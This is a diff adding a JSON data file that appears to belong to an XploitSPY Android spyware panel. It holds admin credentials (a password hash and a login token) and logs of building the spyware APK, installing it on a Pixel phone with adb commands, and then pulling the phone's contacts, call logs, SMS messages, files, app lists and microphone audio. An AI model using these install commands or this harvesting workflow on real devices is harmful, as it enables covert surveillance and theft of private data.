@@ -1,0 +1,552 @@
+{
+  "admin": {
+    "username": "admin",
+    "password": "5f4dcc3b5aa765d61d8327deb882cf99",
+    "loginToken": "3f3a030c7c03b92026f83defaf4de4f8",
+    "logs": [
+      {
+        "time": "2020-01-11T15:23:07.971Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T02:12:17.657Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T02:30:28.360Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T02:42:31.757Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T02:52:36.187Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T02:52:46.647Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: more than one device/emulator\n"
+      },
+      {
+        "time": "2026-12-13T02:54:52.150Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T02:55:46.967Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb -s 10.0.174.152:36445 install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: failed to stat /run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk: No such file or directory\n"
+      },
+      {
+        "time": "2026-12-13T02:55:54.064Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb -s 10.0.174.152:36445 install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: failed to stat /run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk: No such file or directory\n"
+      },
+      {
+        "time": "2026-12-13T02:57:52.372Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T03:03:36.964Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T03:04:00.879Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: more than one device/emulator\n"
+      },
+      {
+        "time": "2026-12-13T03:09:14.419Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T03:09:27.896Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb -s 10.0.174.152:36445 install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: failed to stat /run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk: No such file or directory\n"
+      },
+      {
+        "time": "2026-12-13T03:09:34.393Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb -s 10.0.174.152:36445 install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: failed to stat /run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk: No such file or directory\n"
+      },
+      {
+        "time": "2026-12-13T03:09:54.306Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb -s adb-58290DLCQ0003M-sxc4dU._adb-tls-connect._tcp install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: failed to stat /run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk: No such file or directory\n"
+      },
+      {
+        "time": "2026-12-13T03:16:04.795Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T03:16:23.174Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb -s 10.0.174.152:36445 install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: failed to install /run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk: Failure [INSTALL_FAILED_DEPRECATED_SDK_VERSION: App package must target at least SDK version 24, but found 21]\n"
+      },
+      {
+        "time": "2026-12-13T03:16:40.097Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb -s 10.0.174.152:36445 install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: failed to install /run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk: Failure [INSTALL_FAILED_DEPRECATED_SDK_VERSION: App package must target at least SDK version 24, but found 21]\n"
+      },
+      {
+        "time": "2026-12-13T03:19:22.624Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T03:19:37.046Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb -s 10.0.174.152:36445 install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: failed to install /run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk: Failure [INSTALL_FAILED_DEPRECATED_SDK_VERSION: App package must target at least SDK version 24, but found 21]\n"
+      },
+      {
+        "time": "2026-12-13T05:47:58.443Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T06:08:41.194Z",
+        "type": "ERROR",
+        "message": "Build Failed - Missing URI/Port"
+      },
+      {
+        "time": "2026-12-13T06:08:42.096Z",
+        "type": "ERROR",
+        "message": "Build Failed - Missing URI/Port"
+      },
+      {
+        "time": "2026-12-13T06:12:15.685Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T06:13:18.389Z",
+        "type": "SUCCESS",
+        "message": "ADB Device Paired Successfully!"
+      },
+      {
+        "time": "2026-12-13T06:13:26.568Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: no devices/emulators found\n"
+      },
+      {
+        "time": "2026-12-13T06:15:55.590Z",
+        "type": "ERROR",
+        "message": "ADB Pair Failed - ADB Pair Failed - Command failed: adb pair 10.0.174.152:35959 821491\nerror: protocol fault (couldn't read status message): Success\n"
+      },
+      {
+        "time": "2026-12-13T06:18:01.522Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T06:19:01.215Z",
+        "type": "SUCCESS",
+        "message": "ADB Device Paired Successfully!"
+      },
+      {
+        "time": "2026-12-13T06:19:18.871Z",
+        "type": "SUCCESS",
+        "message": "APK Installed on Device Successfully!"
+      },
+      {
+        "time": "2026-12-13T06:34:36.687Z",
+        "type": "SUCCESS",
+        "message": "Build Succeded!"
+      },
+      {
+        "time": "2026-12-13T06:34:57.501Z",
+        "type": "ERROR",
+        "message": "Install Failed - ADB Install Failed - Command failed: adb -s adb-58290DLCQ0003M-sxc4dU._adb-tls-connect._tcp install -r \"/run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk\"\nadb: failed to install /run/media/kali/usb/comm/server/assets/webpublic/XploitSPY.apk: "
+      },
+      {
+        "time": "2026-12-13T06:36:12.065Z",
+        "type": "SUCCESS",
+        "message": "ADB Device Paired Successfully!"
+      },
+      {
+        "time": "2026-12-13T06:36:49.003Z",
+        "type": "SUCCESS",
+        "message": "APK Installed on Device Successfully!"
+      },
+      {
+        "time": "2026-12-13T07:14:05.622Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Connected"
+      },
+      {
+        "time": "2026-12-13T07:16:37.866Z",
+        "type": "INFO",
+        "message": "Requested 0xLO From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:16:37.885Z",
+        "type": "ERROR",
+        "message": "27623c2860251ab3 GPS Recieved No Data"
+      },
+      {
+        "time": "2026-12-13T07:16:47.879Z",
+        "type": "INFO",
+        "message": "Requested 0xMI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:16:53.181Z",
+        "type": "INFO",
+        "message": "Requested 0xMI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:17:13.633Z",
+        "type": "INFO",
+        "message": "Requested 0xCO From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:17:13.881Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 Contacts Updated - 182 New Contacts Added"
+      },
+      {
+        "time": "2026-12-13T07:17:31.712Z",
+        "type": "INFO",
+        "message": "Requested 0xCL From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:17:33.261Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 Call Log Updated - 1551 New Calls"
+      },
+      {
+        "time": "2026-12-13T07:17:43.493Z",
+        "type": "INFO",
+        "message": "Requested 0xFI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:17:43.615Z",
+        "type": "SUCCESS",
+        "message": "File List Updated"
+      },
+      {
+        "time": "2026-12-13T07:17:49.873Z",
+        "type": "INFO",
+        "message": "Requested 0xFI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:17:49.992Z",
+        "type": "SUCCESS",
+        "message": "File List Updated"
+      },
+      {
+        "time": "2026-12-13T07:17:53.963Z",
+        "type": "INFO",
+        "message": "Requested 0xFI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:17:54.044Z",
+        "type": "SUCCESS",
+        "message": "File List Updated"
+      },
+      {
+        "time": "2026-12-13T07:18:03.174Z",
+        "type": "INFO",
+        "message": "Requested 0xPM From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:18:03.228Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 Permissions Updated"
+      },
+      {
+        "time": "2026-12-13T07:18:14.453Z",
+        "type": "INFO",
+        "message": "Requested 0xPM From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:18:14.561Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 Permissions Updated"
+      },
+      {
+        "time": "2026-12-13T07:18:21.438Z",
+        "type": "INFO",
+        "message": "Requested 0xWI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:18:26.472Z",
+        "type": "INFO",
+        "message": "Requested 0xWI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:18:34.850Z",
+        "type": "INFO",
+        "message": "Requested 0xSM From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:18:39.418Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 SMS List Updated - 1330 New Messages"
+      },
+      {
+        "time": "2026-12-13T07:18:48.762Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Disconnected"
+      },
+      {
+        "time": "2026-12-13T07:24:26.068Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Connected"
+      },
+      {
+        "time": "2026-12-13T07:24:26.068Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Running Queued Commands"
+      },
+      {
+        "time": "2026-12-13T07:24:26.069Z",
+        "type": "INFO",
+        "message": "Requested 0xSM From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:24:26.074Z",
+        "type": "INFO",
+        "message": "Requested 0xIN From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:24:27.526Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 SMS List Updated - 0 New Messages"
+      },
+      {
+        "time": "2026-12-13T07:24:27.534Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 Apps Updated"
+      },
+      {
+        "time": "2026-12-13T07:24:46.003Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Notification Recieved"
+      },
+      {
+        "time": "2026-12-13T07:25:19.018Z",
+        "type": "INFO",
+        "message": "Requested 0xMI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:25:31.552Z",
+        "type": "INFO",
+        "message": "Requested 0xMI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:25:48.292Z",
+        "type": "INFO",
+        "message": "Recieving sound121651863118298852.mp3 from 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:26:06.802Z",
+        "type": "INFO",
+        "message": "Requested 0xSM From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:26:07.048Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 SMS List Updated - 0 New Messages"
+      },
+      {
+        "time": "2026-12-13T07:26:15.777Z",
+        "type": "INFO",
+        "message": "Requested 0xWI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:26:18.958Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Notification Recieved"
+      },
+      {
+        "time": "2026-12-13T07:26:20.115Z",
+        "type": "INFO",
+        "message": "Requested 0xWI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:26:25.010Z",
+        "type": "INFO",
+        "message": "Requested 0xPM From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:26:25.109Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 Permissions Updated"
+      },
+      {
+        "time": "2026-12-13T07:26:35.633Z",
+        "type": "INFO",
+        "message": "Requested 0xFI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:26:39.304Z",
+        "type": "INFO",
+        "message": "Requested 0xFI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:26:39.487Z",
+        "type": "SUCCESS",
+        "message": "File List Updated"
+      },
+      {
+        "time": "2026-12-13T07:26:41.929Z",
+        "type": "INFO",
+        "message": "Requested 0xFI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:28:08.138Z",
+        "type": "INFO",
+        "message": "Requested 0xSM From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:28:21.613Z",
+        "type": "INFO",
+        "message": "Requested 0xFI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:28:27.761Z",
+        "type": "INFO",
+        "message": "Requested 0xFI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:28:30.206Z",
+        "type": "INFO",
+        "message": "Requested 0xFI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:28:32.329Z",
+        "type": "INFO",
+        "message": "Requested 0xFI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:28:49.248Z",
+        "type": "INFO",
+        "message": "Requested 0xCO From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:29:02.185Z",
+        "type": "INFO",
+        "message": "Requested 0xMI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:34:14.145Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Connected"
+      },
+      {
+        "time": "2026-12-13T07:34:14.146Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Running Queued Commands"
+      },
+      {
+        "time": "2026-12-13T07:34:14.146Z",
+        "type": "INFO",
+        "message": "Requested 0xMI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:34:14.234Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Notification Recieved"
+      },
+      {
+        "time": "2026-12-13T07:34:14.263Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Notification Recieved"
+      },
+      {
+        "time": "2026-12-13T07:36:54.127Z",
+        "type": "INFO",
+        "message": "Requested 0xIN From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:36:54.341Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 Apps Updated"
+      },
+      {
+        "time": "2026-12-13T07:37:26.839Z",
+        "type": "INFO",
+        "message": "Requested 0xPM From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:37:26.955Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 Permissions Updated"
+      },
+      {
+        "time": "2026-12-13T07:37:36.488Z",
+        "type": "INFO",
+        "message": "Requested 0xCO From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:37:36.844Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 Contacts Updated - 0 New Contacts Added"
+      },
+      {
+        "time": "2026-12-13T07:41:05.760Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Connected"
+      },
+      {
+        "time": "2026-12-13T07:42:21.620Z",
+        "type": "INFO",
+        "message": "Requested 0xCL From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:42:23.009Z",
+        "type": "SUCCESS",
+        "message": "27623c2860251ab3 Call Log Updated - 0 New Calls"
+      },
+      {
+        "time": "2026-12-13T07:44:19.949Z",
+        "type": "INFO",
+        "message": "Requested 0xFI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:44:20.198Z",
+        "type": "SUCCESS",
+        "message": "File List Updated"
+      },
+      {
+        "time": "2026-12-13T07:44:27.091Z",
+        "type": "INFO",
+        "message": "Requested 0xWI From 27623c2860251ab3"
+      },
+      {
+        "time": "2026-12-13T07:46:00.979Z",
+        "type": "INFO",
+        "message": "27623c2860251ab3 Connected"
+      }
+    ],
+    "ipLog": []
+  },
+  "clients": [
+    {
+      "clientID": "27623c2860251ab3",
+      "firstSeen": "2026-12-13T07:14:05.608Z",
+      "lastSeen": "2026-12-13T07:46:00.950Z",
+      "isOnline": true,
+      "dynamicData": {
+        "clientIP": "10.0.174.152",
+        "clientGeo": {},
+        "device": {
+          "model": "Pixel 10 Pro XL",
+          "manufacture": "Google",
+          "version": "17"
+        }
+      }
+    }
+  ]
+}
